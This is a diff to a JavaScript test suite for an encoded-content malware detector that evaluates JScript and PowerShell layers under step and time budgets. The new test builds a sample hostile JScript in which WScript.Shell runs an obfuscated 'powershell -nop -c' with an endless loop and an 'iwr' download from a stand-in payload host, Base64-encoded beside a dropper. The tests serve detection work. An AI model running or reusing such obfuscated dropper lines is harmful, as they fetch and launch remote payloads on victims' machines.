@@ -1423,14 +1423,33 @@ async function scanAs(src, model, tag) {
   const d = new L.EncodedContentDetector();
   const real = L.JsEval.run;
   const models = [];
-  L.JsEval.run = (s, b, p, o) => { const r = real(s, b, p, model ? o : Object.assign({}, o, { model: false })); models.push(r[0].model || null); return r; };
+  // (The first evaluation's result alone has no effects or needs: the
+  // finder is handed them empty.)
+  const bare = (r) => r.map(x => Object.assign({ effects: [], needs: [], worldMore: { effects: 0, needs: 0, files: 0 }, model: null }, x));
+  L.JsEval.run = (s, b, p, o) => { const r = model ? real(s, b, p, o) : bare(real(s, b, p, Object.assign({}, o, { model: false }))); models.push(r[0].model || null); return r; };
   let list;
   try { list = await d.scan(src, new TextEncoder().encode(src), { fileType: tag || 'js', formatTag: tag || 'js' }); } finally { L.JsEval.run = real; }
   const encs = [], urls = [], rows = [];
   const walk = (fs) => { for (const f of fs || []) { if (!f) continue; encs.push(f.encoding + ':' + f.severity); for (const i of f.iocs || []) { if (i.type === PATTERN) rows.push(i.url); else urls.push(i.url); } walk(f.innerFindings); } };
   walk(list);
   const b = d._finderBudget.scriptEval;
-  return { encs, urls, rows, models: plain(models), b, left: left(b), notes: plain(b.notes || []) };
+  // (With what the file's layers have left of their room, and how many
+  // of the file's notes are taken.)
+  return { encs, urls, rows, models: plain(models), b, left: Object.assign(left(b), { layerRoom: b.layerRoom, notes: (b.notes || []).filter(n => !n.second).length }), notes: plain(b.notes || []) };
+}
+
+// The findings of `off` (name:severity) that `on` lacks: each needs one
+// of its own in `on`, of that name, rated as high or higher.
+function lacks(on, off) {
+  const RANK = ['info', 'low', 'medium', 'high', 'critical'];
+  const have = on.map(e => e.split(':'));
+  const out = [];
+  for (const e of off) {
+    const [name, sev] = e.split(':');
+    const i = have.findIndex(h => h && h[0] === name && RANK.indexOf(h[1]) >= RANK.indexOf(sev));
+    if (i < 0) out.push(e); else have[i] = null;
+  }
+  return out;
 }
 
 test('two evaluations: a command line the script starts is read as without the second, which spent its allowance', async () => {
@@ -1452,7 +1471,7 @@ test('two evaluations: a command line the script starts is read as without the s
   // cmd.exe and PowerShell evaluators) the file's budget is the same.
   assert.deepEqual(on.left, off.left);
   // Every finding and address without the second is there with it.
-  for (const e of off.encs) assert.ok(on.encs.includes(e), e);
+  assert.deepEqual(lacks(on.encs, off.encs), []);
   assert.deepEqual(on.urls, off.urls);
 });
 
@@ -1489,12 +1508,50 @@ test('two evaluations: the allowance is one for all the scripts of a file', asyn
   assert.match(String(on.models[0].stopped), /(?:step|time) budget/);
   // (What a loop cut short left of the allowance is the next one's, and
   // goes the same way.)
-  for (const m of on.models.slice(1)) assert.match(String(m.stopped), /(?:step|time) budget|^not run: the allowance/);
+  for (const m of on.models.slice(1)) assert.ok(/^not run: the allowance/.test(String(m.stopped)) || /(?:step|time) budget/.test(String(m.stopped)), String(m.stopped));
   assert.ok(on.b.model.steps <= 500000 || on.b.model.ms < 1, JSON.stringify(on.b.model));
   for (const v of [off, on]) for (const u of ['http://payload.example.invalid/x', 'http://payload2.example.invalid/x']) assert.ok(v.urls.includes(u), u + ' ' + v.urls.join(' '));
   assert.deepEqual(on.left, off.left);
-  for (const e of off.encs) assert.ok(on.encs.includes(e), e);
+  assert.deepEqual(lacks(on.encs, off.encs), []);
   assert.deepEqual(on.urls, off.urls);
+});
+
+test('two evaluations: a layer only the second found is a finding with what its text says, and is handed to no evaluator: what the file evaluates next has its budget', async () => {
+  // A command line only the second evaluation knows whole (`BuildPath`
+  // is the model's), run in an `eval`: a layer only the second found.
+  // Its PowerShell would take the file's steps (an endless loop).
+  const b64 = (t) => Buffer.from(t).toString('base64');
+  const hidden = 'var fso = new ActiveXObject("Scripting.FileSystemObject"), sh = new ActiveXObject("WScript.Shell");\nvar k = fso.BuildPath("po", "wershell").replace("\\\\", "");\n'
+    + 'eval("sh.Run(\'" + k + " -nop -c \\"while ($true) { $x = [char]65 }; iwr http://payload9.example.invalid/z\\"\')");\n';
+  const r = run(hidden);
+  assert.deepEqual(r.r.added, { layers: 1, resolved: 1 });
+  assert.match(r.r.layers[r.r.layers.length - 1].code, /^sh\.Run\('powershell -nop -c "while/);
+  assert.equal(run(hidden, { model: false }).r.layers.length, 0);
+  // Two scripts the file holds as Base64: that one, then a dropper whose
+  // command line the cmd.exe and PowerShell evaluators read.
+  const next = 'var s = new ActiveXObject("WScript.Shell");\n' + LAUNCH.replace(/\bsh\b/g, 's');
+  const file = 'var a = "' + b64(hidden) + '";\nvar b = "' + b64(next) + '";\n';
+  const off = await scanAs(file, false), on = await scanAs(file, true);
+  assert.ok(off.encs.includes('cmd.exe powershell -Command:critical'), off.encs.join(','));
+  assert.ok(off.urls.includes('http://payload.example.invalid/x'), off.urls.join(' '));
+  // The layer is there, with the address its text holds, and nothing
+  // under it: its command line was not evaluated.
+  assert.ok(on.encs.includes('JScript eval:high'), on.encs.join(','));
+  assert.ok(on.urls.includes('http://payload9.example.invalid/z'), on.urls.join(' '));
+  assert.equal(on.encs.filter(e => /^cmd\.exe powershell/.test(e)).length, off.encs.filter(e => /^cmd\.exe powershell/.test(e)).length);
+  // The file's budget, its layers' room and its notes are as without
+  // the second evaluation; every finding and address is there.
+  assert.deepEqual(on.left, off.left);
+  assert.deepEqual(lacks(on.encs, off.encs), []);
+  for (const u of off.urls) assert.ok(on.urls.includes(u), u);
+  // A note of the second evaluation takes no place among the file's
+  // eight, and the second's own are two at most.
+  const d = new L.EncodedContentDetector();
+  for (let i = 0; i < 3; i++) d._scriptEvalNote('js', 'second ' + i, '', true);
+  for (let i = 0; i < 9; i++) d._scriptEvalNote('js', 'first ' + i, '');
+  const notes = plain(d._scriptEvalBudget().notes);
+  assert.equal(notes.filter(n => n.second).length, 2);
+  assert.equal(notes.filter(n => !n.second).length, 8);
 });
 
 test('two evaluations: any member of WScript, in any case and through an alias, is something of a host: the second runs', async () => {
@@ -1540,7 +1597,7 @@ test('hostile: many scripts in one file, each second evaluation spending what it
     // budget had left, and the rest say they did not run.
     assert.ok(models.filter(m => m && m.ran).length >= 1, name + ' ' + JSON.stringify(models));
     assert.ok(models.filter(m => m && !m.skipped).length >= 8, name + ' ' + JSON.stringify(models));
-    assert.ok(models.some(m => m && m.stopped && /^not run: the allowance|budget/.test(m.stopped)), name + ' ' + JSON.stringify(models));
+    assert.ok(models.some(m => m && m.stopped && (/^not run: the allowance/.test(m.stopped) || /(?:step|time) budget/.test(m.stopped))), name + ' ' + JSON.stringify(models));
     assert.ok(5000000 - b.model.steps <= 5000000 + 70000, name + ' ' + b.model.steps);
     assert.ok(b.away <= 1000 + 1000, name + ' ' + b.away);
     assert.ok(ms < b.ms + 1000 + 3000, name + ' took ' + ms + ' ms');
